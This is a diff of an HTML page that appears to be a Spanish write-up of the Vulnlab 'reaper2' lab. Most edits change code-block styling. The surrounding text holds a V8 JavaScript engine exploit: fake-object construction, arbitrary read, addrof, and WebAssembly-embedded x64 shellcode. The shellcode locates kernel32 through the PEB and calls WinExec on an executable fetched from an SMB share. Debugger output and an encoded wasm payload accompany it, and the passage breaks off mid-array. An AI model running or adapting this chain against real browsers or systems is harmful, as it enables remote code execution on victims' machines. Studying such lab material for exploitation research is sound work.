@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -229,7 +228,7 @@ drw-rw-rw-          0  Sun Apr 28 13:31:48 2024 ..
 <a href="/vulnlab/reaper2/19.png" target="_blank"><div><p><img src="/vulnlab/reaper2/19.png"></p></div></a>
 
 <p class="plain-text">Iniciaremos escribiendo los siguientes helpers, la primera función convierte el tipo <code class="language-plaintext highlighter-rouge">float</code> a <code class="language-plaintext highlighter-rouge">bigint</code>, el siguiente <code class="language-plaintext highlighter-rouge">bigint</code> a <code class="language-plaintext highlighter-rouge">float</code> y el último <code class="language-plaintext highlighter-rouge">bigint</code> a <code class="language-plaintext highlighter-rouge">hexadecimal</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="js"><div class="highlight"><pre class="highlight">
 <code><span class="no">let</span><span class="p"> fi_buf</span><span class="o"> = new</span><span class="na"> ArrayBuffer</span><span class="p">(</span><span class="mi">8</span><span class="p">);
 </span><span class="no">let</span><span class="p"> f_buf</span><span class="o"> = new</span><span class="na"> Float64Array</span><span class="p">(fi_buf);
 </span><span class="no">let</span><span class="p"> i_buf</span><span class="o"> = new</span><span class="na"> BigUint64Array</span><span class="p">(fi_buf);
@@ -250,7 +249,7 @@ drw-rw-rw-          0  Sun Apr 28 13:31:48 2024 ..
 </code></pre></div></div><br>
 
 <p class="plain-text">El número de elementos se almacena en formato <code class="language-plaintext highlighter-rouge">SMI</code> en el campo elements de la tabla, al eliminar un elemento el valor de <code class="language-plaintext highlighter-rouge">elements</code> de disminuye en <code class="language-plaintext highlighter-rouge">2</code> unidades así que podemos ajustar la dirección del objeto eliminando elementos, sabemos que entonces podemos crear un objeto falso en una dirección inferior a la de la tabla.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="js"><div class="highlight"><pre class="highlight">
 <code><span class="no">let</span><span class="p"> receiver</span><span class="o"> = new</span><span class="na"> Set</span><span class="p">();
 </span><span class="no">let</span><span class="p"> other</span><span class="o"> = new</span><span class="na"> Set</span><span class="p">();
 
@@ -284,7 +283,7 @@ DebugPrint: 000001B200049939: [String]:</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al crear una nueva fake array podríamos aprovechar el hecho de que las direcciones de valores como <code class="language-plaintext highlighter-rouge">PACKED_DOUBLE_ELEMENTS</code> o <code class="language-plaintext highlighter-rouge">FixedArray[0]</code> no cambian, sin embargo algo a tener en cuenta que estos valores en remoto podrian podrian ser diferentes.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\user\Desktop\v8_release> </span><span class="am">.\d8.exe</span><span class="c1"> --allow-natives-syntax --harmony-set-methods</span><span class="p">
 V8 version 12.2.0 (candidate)
 d8> %DebugPrint([1.1]);
@@ -297,7 +296,7 @@ DebugPrint: 0000025600049575: [JSArray]
 </code></pre></div></div><br>
 
 <p class="plain-text">Si creamos una matriz falsa y un objeto falso en esa ubicación podemos escribir el valor colocando una dirección aleatoria dentro de <code class="language-plaintext highlighter-rouge">v8</code> en el campo <code class="language-plaintext highlighter-rouge">elements</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="js"><div class="highlight"><pre class="highlight">
 <code><span class="no">let</span><span class="p"> receiver</span><span class="o"> = new</span><span class="na"> Set</span><span class="p">();
 </span><span class="no">let</span><span class="p"> other</span><span class="o"> = new</span><span class="na"> Set</span><span class="p">();
 
@@ -339,7 +338,7 @@ fake_arr_struct[</span><span class="mi">1</span><span class="p">]</span><span cl
 </code></pre></div></div><br>
 
 <p class="plain-text">Si insertamos una marca en <code class="language-plaintext highlighter-rouge">fake_arr</code> como <code class="language-plaintext highlighter-rouge">0x4141414141414141</code> luego podemos simplemente buscarlo en memoria en tiempo de ejecución y obtener su dirección.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="js"><div class="highlight"><pre class="highlight">
 <code><span class="no">function </span><span class="na">aar</span><span class="p">(</span><span class="ra">addr</span><span class="p">) {
     elements </span><span class="o">=</span><span class="p"> addr</span><span class="o"> -</span><span class="mi"> 8n</span><span class="o"> +</span><span class="mi"> 1n</span><span class="p">;
     fake_arr_struct[</span><span class="mi">2</span><span class="p">]</span><span class="o"> =</span><span class="p"> itof(elements </span><span class="o">| </span><span class="p">length</span><span class="o"> &lt&lt</span><span class="mi"> 32n</span><span class="p">);
@@ -411,7 +410,7 @@ DebugPrint: 000000BB0004A4F1: [JSArray]</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Asignamos una matriz de objetos en <code class="language-plaintext highlighter-rouge">fake_arr</code> y la coloca en la matriz de objetos, la dirección puede servir como marcador para encontrar la dirección de la matriz, podemos obtenerla buscando la dirección en memoria iniciando en <code class="language-plaintext highlighter-rouge">fake_arr</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="js"><div class="highlight"><pre class="highlight">
 <code><span class="no">let</span><span class="p"> fake_arr_struct;
 </span><span class="no">let</span><span class="p"> obj_arr;
 
@@ -423,7 +422,7 @@ other.</span><span class="na">keys</span><span class="o"> =</span><span class="p
 }</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="js"><div class="highlight"><pre class="highlight">
 <code><span class="p">marker </span><span class="o">=</span><span class="p"> fake_arr_addr</span><span class="o"> +</span><span class="mi"> 1n</span><span class="p">;
 obj_arr[</span><span class="mi">0</span><span class="p">]</span><span class="o"> =</span><span class="p"> fake_arr;
 </span><span class="no">let</span><span class="p"> obj_arr_addr</span><span class="o"> =</span><span class="p"> fake_arr_addr</span><span class="o"> +</span><span class="mi"> 0x30n</span><span class="p">;
@@ -448,7 +447,7 @@ DebugPrint: 000001960004A8F9: [JSArray]
 </code></pre></div></div><br>
 
 <p class="plain-text">Con la función <code class="language-plaintext highlighter-rouge">addrof</code> podemos obtener la dirección de un aleatorio insertando ese objeto aleatorio en la matriz de objetos y leyendo su valor en <code class="language-plaintext highlighter-rouge">obj_arr[0]</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="js"><div class="highlight"><pre class="highlight">
 <code><span class="no">function</span><span class="na"> addrof</span><span class="p">(</span><span class="ra">obj</span><span class="p">) {
     obj_arr[</span><span class="mi">0</span><span class="p">]</span><span class="o"> =</span><span class="p"> obj;
     </span><span class="o">return</span><span class="p"> ftoi(aar(obj_arr_addr)) </span><span class="o">&</span><span class="mi"> 0xffffffffn</span><span class="p">;
@@ -466,7 +465,7 @@ DebugPrint: 000003CC0005C411: [JS_OBJECT_TYPE]</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al compilar las instrucciones en <code class="language-plaintext highlighter-rouge">WebAssembly</code> las constantes se insertan como un código, iniciamos convirtiendo los qwords a constantes flotantes <code class="language-plaintext highlighter-rouge">f64.const</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="js"><div class="highlight"><pre class="highlight">
 <code><span class="no">let</span><span class="p"> shellcode</span><span class="o"> =</span><span class="p"> [
     </span><span class="mi">0x4141414141414141n</span><span class="p">,
     </span><span class="mi">0x4242424242424242n</span><span class="p">,
@@ -476,7 +475,7 @@ DebugPrint: 000003CC0005C411: [JS_OBJECT_TYPE]</span>
     </span><span class="na">console</span><span class="p">.</span><span class="no">log</span><span class="p">(</span><span class="s">'f64.const '</span><span class="o"> +</span><span class="p"> itof(shellcode[i]));</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\user\Desktop\v8_release> </span><span class="am">.\d8.exe</span><span class="p"> .\file.js
 f64.const 2261634.5098039214
 f64.const 156842099844.51764
@@ -484,7 +483,7 @@ PS C:\Users\user\Desktop\v8_release></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora necesitamos convertir de formato de texto a <code class="language-plaintext highlighter-rouge">WebAssembly</code> usando <code class="language-plaintext highlighter-rouge">wat2wasm</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="wat"><div class="highlight"><pre class="highlight">
 <code><span class="p">(</span><span class="no">module</span><span class="p">
     (func (</span><span class="o">export</span><span class="s"> "main"</span><span class="p">)
         f64.const</span><span class="mi"> 2261634.5098039214</span><span class="p">
@@ -541,7 +540,7 @@ PS C:\Users\user\Desktop\v8_release></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Podemos pasar el archivo <code class="language-plaintext highlighter-rouge">wasm</code> a un array de enteros usando el siguiente script, una vez lo agregamos al exploit y creamos un <code class="language-plaintext highlighter-rouge">main</code> a partir de la instancia.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="o">with</span><span class="no"> open</span><span class="p">(</span><span class="s">"file.wasm"</span><span class="p">,</span><span class="s"> "rb"</span><span class="p">)</span><span class="o"> as</span><span class="p"> file:
     wasmCode </span><span class="o">=</span><span class="p"> file.read()
 
@@ -558,7 +557,7 @@ wasmCode_arr </span><span class="o">= </span><span class="p">[]
 [0, 97, 115, 109, 1, 0, 0, 0, 1, 4, 1, 96, 0, 0, 3, 2, 1, 0, 7, 8, 1, 4, 109, 97, 105, 110, 0, 0, 10, 23, 1, 21, 0, 68, 65, 65, 65, 65, 65, 65, 65, 65, 68, 66, 66, 66, 66, 66, 66, 66, 66, 15, 11]</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="js"><div class="highlight"><pre class="highlight">
 <code><span class="no">let</span><span class="p"> wasmCode</span><span class="o"> = new</span><span class="na"> Uint8Array</span><span class="p">([</span><span class="mi">0</span><span class="p">,</span><span class="mi"> 97</span><span class="p">,</span><span class="mi"> 115</span><span class="p">,</span><span class="mi"> 109</span><span class="p">,</span><span class="mi"> 1</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 1</span><span class="p">,</span><span class="mi"> 4</span><span class="p">,</span><span class="mi"> 1</span><span class="p">,</span><span class="mi"> 96</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 3</span><span class="p">,</span><span class="mi"> 2</span><span class="p">,</span><span class="mi"> 1</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 7</span><span class="p">,</span><span class="mi"> 8</span><span class="p">,</span><span class="mi"> 1</span><span class="p">,</span><span class="mi"> 4</span><span class="p">,</span><span class="mi"> 109</span><span class="p">,</span><span class="mi"> 97</span><span class="p">,</span><span class="mi"> 105</span><span class="p">,</span><span class="mi"> 110</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 10</span><span class="p">,</span><span class="mi"> 23</span><span class="p">,</span><span class="mi"> 1</span><span class="p">,</span><span class="mi"> 21</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 65</span><span class="p">,</span><span class="mi"> 65</span><span class="p">,</span><span class="mi"> 65</span><span class="p">,</span><span class="mi"> 65</span><span class="p">,</span><span class="mi"> 65</span><span class="p">,</span><span class="mi"> 65</span><span class="p">,</span><span class="mi"> 65</span><span class="p">,</span><span class="mi"> 65</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 66</span><span class="p">,</span><span class="mi"> 66</span><span class="p">,</span><span class="mi"> 66</span><span class="p">,</span><span class="mi"> 66</span><span class="p">,</span><span class="mi"> 66</span><span class="p">,</span><span class="mi"> 66</span><span class="p">,</span><span class="mi"> 66</span><span class="p">,</span><span class="mi"> 66</span><span class="p">,</span><span class="mi"> 15</span><span class="p">,</span><span class="mi"> 11</span><span class="p">]);
 </span><span class="no">let</span><span class="p"> wasmModule</span><span class="o"> = new</span><span class="p"> WebAssembly.Module(wasmCode);
 </span><span class="no">let</span><span class="p"> wasmInstance </span><span class="o">= new</span><span class="p"> WebAssembly.Instance(wasmModule);
@@ -578,7 +577,7 @@ DebugPrint: 000002240019A979: [WasmInstanceObject] in OldSpace
  - jump_table_start: 0000006328D01000</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> dq 0x2240019A979 - 1
 00000224`0019a978  000006cd`00191161 000006cd`000006cd
 00000224`0019a988  00000e69`000006cd 00000e69`00006175
@@ -600,7 +599,7 @@ DebugPrint: 000002240019A979: [WasmInstanceObject] in OldSpace
 <code><span class="p">d8> main();</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> g
 Breakpoint 1 hit
 d8!CrashForExceptionInNonABICompliantCodeRange+0x8be392:
@@ -628,7 +627,7 @@ d8!CrashForExceptionInNonABICompliantCodeRange+0x8be396:
 </code></pre></div></div><br>
 
 <p class="plain-text">Podemos ver que las constantes del texto se agregan directamente en el código, podemos usar esto para insertar un shellcode y sobrescribir la dirección con la del <code class="language-plaintext highlighter-rouge">shellcode</code>, al hacerlo saltará a esa ubicación, algo a tener en cuenta es que solo podemos ingresar <code class="language-plaintext highlighter-rouge">8</code> bytes por lo que deberemos ejecutar un shellcode, pero necesitamos encadenar varios <code class="language-plaintext highlighter-rouge">jmp</code> que se encuentran a <code class="language-plaintext highlighter-rouge">9</code> bytes de distancia.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> u rip L11
 00000063`28d01800 55                   push    rbp
 00000063`28d01801 4889e5               mov     rbp,rsp
@@ -650,7 +649,7 @@ d8!CrashForExceptionInNonABICompliantCodeRange+0x8be396:
 </code></pre></div></div><br>
 
 <p class="plain-text">La distancia entre el final del primer qword y el segundo es de <code class="language-plaintext highlighter-rouge">7</code> bytes pero <code class="language-plaintext highlighter-rouge">2</code> de ellos los usaremos para el <code class="language-plaintext highlighter-rouge">jmp</code> que ejecutará la siguiente parte del shellcode.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> dq 0x6328d0181a L1
 00000063`28d0181a  41414141`41414141
 
@@ -659,7 +658,7 @@ d8!CrashForExceptionInNonABICompliantCodeRange+0x8be396:
 </code></pre></div></div><br>
 
 <p class="plain-text">Si enviamos <code class="language-plaintext highlighter-rouge">2</code> qwords iguales como parte de una optimización no escribirá de nuevo el segundo qword sino que usará una referencia al primero para ahorrar bytes.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> u rip L11
 00000044`d9981800 55                   push    rbp
 00000044`d9981801 4889e5               mov     rbp,rsp
@@ -684,7 +683,7 @@ d8!CrashForExceptionInNonABICompliantCodeRange+0x8be396:
 </code></pre></div></div><br>
 
 <p class="plain-text">Para evitarlo cuando necesitemos enviar instrucciones iguales agregaremos una instrucción <code class="language-plaintext highlighter-rouge">nop</code> cada vez para desplazar los bytes haciéndolos diferentes.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">shellcode </span><span class="o">=</span><span class="p"> [
     asm(</span><span class="s">"push rax;"</span><span class="p">),
     asm(</span><span class="s">"nop; push rax;"</span><span class="p">),
@@ -693,7 +692,7 @@ d8!CrashForExceptionInNonABICompliantCodeRange+0x8be396:
 </code></pre></div></div><br>
 
 <p class="plain-text">Iniciamos la parte del shellcoding, lo primero será obtener la dirección base de <code class="language-plaintext highlighter-rouge">kernel32</code>, lo haremos mediante el método <code class="language-plaintext highlighter-rouge">TEB</code>, en x64 el registro <code class="language-plaintext highlighter-rouge">gs</code> contiene un puntero a él, y en el offset <code class="language-plaintext highlighter-rouge">0x60</code> encontramos un puntero a la estructura <code class="language-plaintext highlighter-rouge">PEB</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> dt ntdll!_TEB @$teb
    +0x000 NtTib            : _NT_TIB
    +0x038 EnvironmentPointer : (null) 
@@ -704,7 +703,7 @@ d8!CrashForExceptionInNonABICompliantCodeRange+0x8be396:
 </code></pre></div></div><br>
 
 <p class="plain-text">Dentro del <code class="language-plaintext highlighter-rouge">PEB</code> hay un puntero a la estructura <code class="language-plaintext highlighter-rouge">_PEB_LDR_DATA</code> con un offset de <code class="language-plaintext highlighter-rouge">0x18</code> que hace referencia a <code class="language-plaintext highlighter-rouge">3</code> listas doble enlazadas que muestran los módulos cargados.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> dt ntdll!_PEB 0x2d6c75a000
    +0x000 InheritedAddressSpace : 0 ''
    +0x001 ReadImageFileExecOptions : 0 ''
@@ -725,7 +724,7 @@ d8!CrashForExceptionInNonABICompliantCodeRange+0x8be396:
 </code></pre></div></div><br>
 
 <p class="plain-text">WinDbg describe el campo <code class="language-plaintext highlighter-rouge">InMemoryOrderModuleList</code> como una lista doblemente enlazada, que apunta a los módulos cargados, este campo accede a los módulos en orden de colocación en memoria, la entrada <code class="language-plaintext highlighter-rouge">Flink</code> accede al siguiente módulo.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> dt ntdll!_PEB_LDR_DATA 0x7ffdd1e76440
    +0x000 Length           : 0x58
    +0x004 Initialized      : 0x1 ''
@@ -744,7 +743,7 @@ d8!CrashForExceptionInNonABICompliantCodeRange+0x8be396:
 </code></pre></div></div><br>
 
 <p class="plain-text">Al mostrar la estructura restando <code class="language-plaintext highlighter-rouge">0x8</code> de la direccion de la estructura <code class="language-plaintext highlighter-rouge">_LIST_ENTRY</code> para llegar al principio de la estructura <code class="language-plaintext highlighter-rouge">_LDR_DATA_TABLE_ENTRY</code>, muestra que la estructura contiene un campo llamado <code class="language-plaintext highlighter-rouge">DllBase</code> con la base del módulo, siguiendo el orden el siguiente campo cargado en memoria deberia ser el <code class="language-plaintext highlighter-rouge">ntdll.dll</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> dt ntdll!_LDR_DATA_TABLE_ENTRY poi(0x7ffdd1e76440 + 0x20 - 0x10) 
    +0x000 InLoadOrderLinks : _LIST_ENTRY [ 0x00000203`5daa2960 - 0x00007ffd`d1e76450 ]
    +0x010 InMemoryOrderLinks : _LIST_ENTRY [ 0x00000203`5daa2970 - 0x00007ffd`d1e76460 ]
@@ -767,7 +766,7 @@ d8!CrashForExceptionInNonABICompliantCodeRange+0x8be396:
 </code></pre></div></div><br>
 
 <p class="plain-text">El tercer campo en la lista doblemente enlazada es <code class="language-plaintext highlighter-rouge">kernel32.dll</code>, y ya que en el recurso <code class="language-plaintext highlighter-rouge">smb</code> se nos otorga el de la máquina podemos calcular su offset a <code class="language-plaintext highlighter-rouge">WinExec</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> dt ntdll!_LDR_DATA_TABLE_ENTRY poi(poi(poi(0x7ffdd1e76440 + 0x20 )) - 0x10)  
    +0x000 InLoadOrderLinks : _LIST_ENTRY [ 0x00000203`5daa7df0 - 0x00000203`5daa2960 ]
    +0x010 InMemoryOrderLinks : _LIST_ENTRY [ 0x00000203`5daa7e00 - 0x00000203`5daa2970 ]
@@ -783,7 +782,7 @@ Evaluate expression: 4736 = 00000000`00001280</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Crearemos un script en python, la primera parte guarda en <code class="language-plaintext highlighter-rouge">rbx</code> la dirección de la función <code class="language-plaintext highlighter-rouge">WinExec</code>, luego empujamos al stack poco a poco la string de un archivo <code class="language-plaintext highlighter-rouge">exe</code> cargado desde un recurso <code class="language-plaintext highlighter-rouge">smb</code>, al final luego de mover la string completa a <code class="language-plaintext highlighter-rouge">rcx</code> y el valor de <code class="language-plaintext highlighter-rouge">SW_SHOW</code> a <code class="language-plaintext highlighter-rouge">rdx</code> llamamos a la función, cada uno de los valores del array debe ser menor a <code class="language-plaintext highlighter-rouge">6</code> para dejar espacio al <code class="language-plaintext highlighter-rouge">jmp</code> que saltará a los siguientes 6 bytes.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> asm, context
 
@@ -820,7 +819,7 @@ shellcode</span><span class="o"> =</span><span class="p"> [
 </code></pre></div></div><br>
 
 <p class="plain-text">Por cada uno de los valores rellenamos a <code class="language-plaintext highlighter-rouge">6</code> bytes usando nops y terminamos agregando el salto de <code class="language-plaintext highlighter-rouge">9</code> bytes saltando a la siguiente parte del shellcode.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="o">for</span><span class="p"> i</span><span class="o"> in</span><span class="no"> range</span><span class="p">(</span><span class="no">len</span><span class="p">(shellcode)):
     shellcode[i]</span><span class="o"> =</span><span class="p"> shellcode[i].ljust(</span><span class="mi">6</span><span class="p">, asm(</span><span class="s">"nop"</span><span class="p">))
     </span><span class="o">if</span><span class="p"> i</span><span class="o"> !=</span><span class="no"> len</span><span class="p">(shellcode) </span><span class="o">- </span><span class="mi">1</span><span class="p">:
@@ -859,7 +858,7 @@ shellcode</span><span class="o"> =</span><span class="p"> [
 </code></pre></div></div><br>
 
 <p class="plain-text">Los primeros <code class="language-plaintext highlighter-rouge">8</code> qwords se almacenan en un registro pero a partir del <code class="language-plaintext highlighter-rouge">9</code> se agrega una instrucción <code class="language-plaintext highlighter-rouge">vmovsd</code> que guarda el valor en una variable, pero esta instrucción aumenta <code class="language-plaintext highlighter-rouge">5</code> bytes de distancia entre los qwords, luego del valor <code class="language-plaintext highlighter-rouge">20</code> la instrucción contiene <code class="language-plaintext highlighter-rouge">3</code> bytes más por lo que la instrucción <code class="language-plaintext highlighter-rouge">jmp</code> saltará un par de bytes más.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> u rip L4d
 00000290`0eb01800 55                   push    rbp
 00000290`0eb01801 4889e5               mov     rbp,rsp
@@ -941,7 +940,7 @@ shellcode</span><span class="o"> =</span><span class="p"> [
 </code></pre></div></div><br>
 
 <p class="plain-text">En los primeros ejecutaremos la instrucción <code class="language-plaintext highlighter-rouge">jmp</code> será de <code class="language-plaintext highlighter-rouge">9</code> bytes más adelante, los siguientes saltarán <code class="language-plaintext highlighter-rouge">5</code> bytes más adelante y los últimos <code class="language-plaintext highlighter-rouge">8</code> bytes más que el primero.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="o">for</span><span class="p"> i</span><span class="o"> in</span><span class="no"> range</span><span class="p">(</span><span class="no">len</span><span class="p">(shellcode)):
     shellcode[i]</span><span class="o"> =</span><span class="p"> shellcode[i].ljust(</span><span class="mi">6</span><span class="p">, asm(</span><span class="s">"nop"</span><span class="p">))
     </span><span class="o">if</span><span class="p"> i</span><span class="o"> !=</span><span class="no"> len</span><span class="p">(shellcode)</span><span class="o"> -</span><span class="mi"> 1</span><span class="p">:
@@ -985,7 +984,7 @@ shellcode</span><span class="o"> =</span><span class="p"> [
 0xd3ff30ec8348n,</span>
 </code></pre></div></div><br>
   
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="js"><div class="highlight"><pre class="highlight">
 <code><span class="no">let</span><span class="p"> wasmCode</span><span class="o"> = new</span><span class="na"> Uint8Array</span><span class="p">([</span><span class="mi">0</span><span class="p">,</span><span class="mi"> 97</span><span class="p">,</span><span class="mi"> 115</span><span class="p">,</span><span class="mi"> 109</span><span class="p">,</span><span class="mi"> 1</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 1</span><span class="p">,</span><span class="mi"> 4</span><span class="p">,</span><span class="mi"> 1</span><span class="p">,</span><span class="mi"> 96</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 3</span><span class="p">,</span><span class="mi"> 2</span><span class="p">,</span><span class="mi"> 1</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 7</span><span class="p">,</span><span class="mi"> 8</span><span class="p">,</span><span class="mi"> 1</span><span class="p">,</span><span class="mi"> 4</span><span class="p">,</span><span class="mi"> 109</span><span class="p">,</span><span class="mi"> 97</span><span class="p">,</span><span class="mi"> 105</span><span class="p">,</span><span class="mi"> 110</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 10</span><span class="p">,</span><span class="mi"> 222</span><span class="p">,</span><span class="mi"> 1</span><span class="p">,</span><span class="mi"> 1</span><span class="p">,</span><span class="mi"> 219</span><span class="p">,</span><span class="mi"> 1</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 72</span><span class="p">,</span><span class="mi"> 49</span><span class="p">,</span><span class="mi"> 201</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 235</span><span class="p">,</span><span class="mi"> 7</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 101</span><span class="p">,</span><span class="mi"> 72</span><span class="p">,</span><span class="mi"> 139</span><span class="p">,</span><span class="mi"> 113</span><span class="p">,</span><span class="mi"> 96</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 235</span><span class="p">,</span><span class="mi"> 7</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 72</span><span class="p">,</span><span class="mi"> 139</span><span class="p">,</span><span class="mi"> 118</span><span class="p">,</span><span class="mi"> 24</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 235</span><span class="p">,</span><span class="mi"> 7</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 72</span><span class="p">,</span><span class="mi"> 139</span><span class="p">,</span><span class="mi"> 118</span><span class="p">,</span><span class="mi"> 32</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 235</span><span class="p">,</span><span class="mi"> 7</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 72</span><span class="p">,</span><span class="mi"> 139</span><span class="p">,</span><span class="mi"> 54</span><span class="p">,</span><span class="mi"> 72</span><span class="p">,</span><span class="mi"> 173</span><span class="p">,</span><span 